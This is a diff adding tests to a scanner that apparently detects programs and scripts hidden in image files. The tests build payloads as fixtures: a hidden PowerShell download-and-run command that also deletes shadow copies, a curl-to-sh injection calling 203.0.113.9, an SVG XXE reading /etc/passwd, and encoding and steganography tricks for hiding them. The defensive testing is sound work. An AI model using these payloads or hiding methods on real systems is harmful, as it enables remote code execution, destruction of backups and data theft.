@@ -100,6 +100,62 @@ def test_scrambled_program_and_script_after_a_picture():
     assert r["score"] >= 45
 
 
+SCRIPT = b"powershell -w hidden -c \"IEX (New-Object Net.WebClient).DownloadString('http://203.0.113.9/a.ps1'); vssadmin delete shadows /all /quiet\""
+KEY = lambda b, k: bytes(c ^ k[i % len(k)] for i, c in enumerate(b))
+JPG = b"\xff\xd8\xff\xe0\0\x10JFIF\0\1\1\0\0\1\0\1\0\0" + b"\xff\xda\0\x08\1\1\0\0\x3f\0" + bytes(range(1, 200)) * 4 + b"\xff\xd9"
+
+
+@pytest.mark.parametrize("name,way", [("plain Base64", base64.b64encode), ("marked Base64", lambda b: b"<<BASE64_START>>" + base64.b64encode(b) + b"<<BASE64_END>>"), ("backwards Base64", lambda b: base64.b64encode(b)[::-1]), ("swapped letter", lambda b: base64.b64encode(b).replace(b"A", b"@")),
+                                      ("hex", lambda b: b.hex().encode()), ("zlib", zlib.compress), ("one key", lambda b: KEY(b, b"Z")), ("long key", lambda b: KEY(b, b"SecretKey")), ("added", lambda b: bytes((c + 7) & 255 for c in b)), ("twice", lambda b: base64.b64encode(zlib.compress(b)))])
+def test_scrambled_programs_after_a_picture(name, way):
+    for front in (png(), JPG):
+        r, L = scan(front + way(exe()))
+        assert r["score"] >= 60 and any("program" in x.lower() or "Base64" in x for x in L), name
+
+
+def test_scripts_in_the_notes():
+    seg = lambda m, d: b"\xff" + bytes([m]) + struct.pack(">H", len(d) + 2) + d
+    note = lambda k, d: png()[:33] + ch(k, d) + png()[33:]
+    wide = base64.b64encode(SCRIPT.decode().encode("utf-16-le"))
+    for data in (note(b"tEXt", b"Comment\0" + SCRIPT), note(b"zTXt", b"Comment\0\0" + zlib.compress(SCRIPT)), note(b"iTXt", b"Comment\0\1\0\0\0" + zlib.compress(SCRIPT)), note(b"iCCP", b"x\0\0" + zlib.compress(SCRIPT)),
+                 JPG[:2] + seg(0xFE, SCRIPT) + JPG[2:], JPG[:2] + seg(0xE1, b"Exif\0\0junk\1\2" + wide) + JPG[2:], b"GIF89a\1\0\1\0\0\0\0\x21\xfe" + bytes([len(SCRIPT)]) + SCRIPT + b"\0;"):
+        r, L = scan(data)
+        assert r["score"] >= 60, (data[:60], r["why"])
+
+
+def test_more_ways_to_use_pixels():
+    e, w = exe(), 64
+    size = lambda n: (n // (w * 3) + 9)
+    back = lambda px: bytes(px[i + 2 - 2 * (i % 3)] if i - i % 3 + 2 < len(px) else px[i] for i in range(len(px)))
+    base = lambda h: bytearray(random.Random(4).randbytes(w * h * 3))
+    h = size(len(e))
+    first = e.ljust(w * h * 3, b"\0")
+    rows = [first[i:i + w * 3] for i in range(0, len(first), w * 3)]
+    pics = {"backwards colors": back(first), "upside down": b"".join(rows[::-1]), "scrambled": KEY(first, b"key"), "after a gap": bytes(base(h))[:1500] + e + bytes(base(h))[1500 + len(e):], "script": SCRIPT.ljust(w * h * 3, b"\0")}
+    for n in (2, 4):
+        d = [e_ >> s & (1 << n) - 1 for e_ in e for s in range(8 - n, -1, -n)]
+        H = size(len(d))
+        px = base(H)
+        for i, v in enumerate(d): px[i] = px[i] >> n << n | v
+        pics[f"{n} bits"] = bytes(px)
+    H = size(len(SCRIPT) * 3)
+    px = base(H)
+    for i, c in enumerate(SCRIPT + bytes(w)): px[i * 3 + 2] = px[i * 3 + 2] & 240 | c >> 4; px[i * 3 + 1] = px[i * 3 + 1] & 240 | c & 15
+    pics["Invoke-PSImage"] = bytes(px)
+    for n, px in pics.items():
+        r, L = scan(png(w=w, h=len(px) // (w * 3), px=px[:len(px) // (w * 3) * w * 3]))
+        assert r["score"] >= 60 and any("pixels" in x for x in L), n
+
+
+def test_pictures_that_attack_the_viewer():
+    svg = b'<svg xmlns="http://www.w3.org/2000/svg">%s</svg>'
+    for name, data, least in (("a.png", b"push graphic-context\nfill 'url(https://127.0.0.1/x.jpg\"|curl http://203.0.113.9/a|sh\")'\npop graphic-context", 60), ("a.wmf", b"\1\0\x09\0\0\3" + bytes(12) + struct.pack("<IHHH", 10, 0x0626, 9, 22) + bytes(40), 60),
+                              ("a.svg", b'<!DOCTYPE svg [<!ENTITY x SYSTEM "file:///etc/passwd">]>' + svg % b"<text>&x;</text>", 30), ("a.svg", svg % b'<foreignObject><iframe src="http://203.0.113.9/"></iframe></foreignObject>', 30),
+                              ("a.png", png()[:16] + struct.pack(">II", 60000, 60000) + png()[24:], 30)):
+        assert scan(data, name)[0]["score"] >= least, name
+    assert scan(svg % b'<rect width="9" height="9"/>', "a.svg")[0]["score"] == 0
+
+
 def test_iso_that_starts_like_a_picture():
     iso = bytearray(png(b"x" * 100).ljust(0x8000, b"\0") + b"\1CD001\1\0" + bytes(4000))
     out, flags, outer = hide.find(bytes(iso), "png")
@@ -120,6 +176,8 @@ def test_hostile_files_cannot_stall_or_break_it():
     random.seed(3)
     good = [png(b"\n" + BAD) + exe() + zipped({"a": b"b"}), png() + b"koly\0\0\0\4\0\0\2\0" + b"\xff" * 900, b"BM" + b"\xff" * 4000, png() + b"PK\5\6" * 50000, b"\xff\xd8\xff" + b"\xff\0" * 90000]
     fake = b"MZ" + bytes(58) + struct.pack("<I", 64) + b"PE\0\0" + bytes(60)
+    good += [png(b"curl " * 40000), png() + base64.b64encode(zlib.compress(zlib.compress(zlib.compress(bytes(60_000_000))))), b"GIF89a\xff\xff\xff\xff\xf7\0\0" + bytes(768) + b"\x2c" + bytes(4) + b"\xff\xff\xff\xff\0\x08" + (b"\xff" + b"\0\1\4" * 85) * 900, b"II*\0\x08\0\0\0" + b"\xff" * 9000,
+             b"RIFF\xff\xff\0\0WEBP" + b"ABCD\0\0\0\0" * 9000, b"\0\0\0\x18ftypisom" + bytes(12) + b"\0\0\0\x08free" * 9000]
     t = time.time()
     hide.find(png() + fake * 60000, "png")
     hide.find(png(w=50000, h=2, px=bytes(300000)), "png")
